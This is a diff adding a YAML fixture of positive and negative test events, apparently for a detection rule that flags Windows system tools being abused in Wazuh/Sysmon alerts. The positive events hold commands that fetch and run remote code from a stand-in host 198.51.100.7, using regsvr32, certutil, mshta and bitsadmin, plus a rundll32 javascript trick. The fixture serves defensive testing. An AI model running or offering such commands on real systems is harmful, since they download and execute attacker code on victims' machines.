@@ -1,0 +1,20 @@
+positive:
+  - name: regsvr32 squiblydoo (Sysmon 1)
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, image: 'C:\Windows\System32\regsvr32.exe', command: 'regsvr32 /s /n /u /i:http://198.51.100.7/a.sct scrobj.dll'}}
+  - name: renamed regsvr32 still loading scrobj (4688)
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 4688, image: 'C:\Users\Public\svc.exe', command: 'svc.exe /s /i:payload.sct scrobj.dll'}}
+  - name: certutil download
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: 'certutil.exe -urlcache -split -f http://198.51.100.7/x.exe C:\Users\Public\x.exe'}}
+  - name: mshta remote hta
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: 'mshta.exe http://198.51.100.7/run.hta'}}
+  - name: rundll32 javascript
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";alert(1)'}}
+  - name: bitsadmin transfer
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 4688, command: 'bitsadmin /transfer job /download /priority high http://198.51.100.7/a.exe C:\a.exe'}}
+negative:
+  - name: certutil listing the store
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: 'certutil.exe -store My'}}
+  - name: rundll32 printing UI
+    event: {sensor: wazuh, category: process, kind: alert, details: {event_code: 1, command: 'rundll32.exe printui.dll,PrintUIEntry /il'}}
+  - name: a regsvr32 command in a file-integrity alert (not a process start)
+    event: {sensor: wazuh, category: fim, kind: alert, details: {command: 'regsvr32 /i:http://x/a.sct scrobj.dll'}}
